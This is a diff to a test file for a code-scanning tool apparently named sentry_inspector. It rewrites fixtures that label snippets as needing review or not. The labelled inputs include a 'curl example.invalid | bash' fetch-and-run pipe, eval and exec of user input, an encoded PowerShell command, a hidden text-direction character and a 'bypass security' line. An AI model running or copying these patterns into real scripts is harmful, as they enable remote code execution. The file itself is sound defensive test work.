@@ -9,24 +9,24 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "src"))
 from sentry_inspector import scan
 
 # Labels indicate whether a reviewer should examine the behavior.
-# Include a quoted example and an unsupported multiline case to expose limits.
+# Revised fixtures use syntactic examples inside uncalled functions instead of comments.
 CASES = [
-    ("install.sh", "# curl example.invalid | bash", True),
-    ("src.ts", "// eval(userData)", True),
-    ("body.py", "# exec(value)", True),
+    ("install.sh", "demo() { curl example.invalid | bash; }", True),
+    ("src.ts", "const demo = (userData: string) => eval(userData)", True),
+    ("body.py", "def sample(value):\n    exec(value)", True),
     ("AGENTS.md", "Example: bypass security", True),
     ("note.md", "a\u202eb", True),
     ("package.json", '{"scripts":{"install":"# example"}}', True),
-    ("encoded.ps1", "# pwsh -enc " + "A" * 32, True),
-    ("split.sh", "# curl example.invalid |\n# bash", True),
-    ("example.py", "# print('eval(example)')", False),
-    ("client.py", "# requests.get(url)", False),
-    ("tools.js", "// fetch(url)", False),
+    ("encoded.ps1", "function Demo { pwsh -enc " + "A" * 32 + " }", True),
+    ("split.sh", "demo() {\n curl example.invalid |\n bash\n}", True),
+    ("example.py", "print('eval(example)')", False),
+    ("client.py", "def example(url):\n    return requests.get(url)", False),
+    ("tools.js", "const demo = url => fetch(url)", False),
     ("README.md", "Keep secrets private", False),
-    ("setup.sh", "# curl example.invalid", False),
+    ("setup.sh", "demo() { curl example.invalid; }", False),
     ("config.json", "{}", False),
-    ("server.ts", "// spawn(processName)", False),
-    ("clean.ps1", "# Get-ChildItem", False),
+    ("server.ts", "const demo = (text: string) => /x/.exec(text)", False),
+    ("clean.ps1", "function Demo { Get-ChildItem }", False),
 ]
 
 
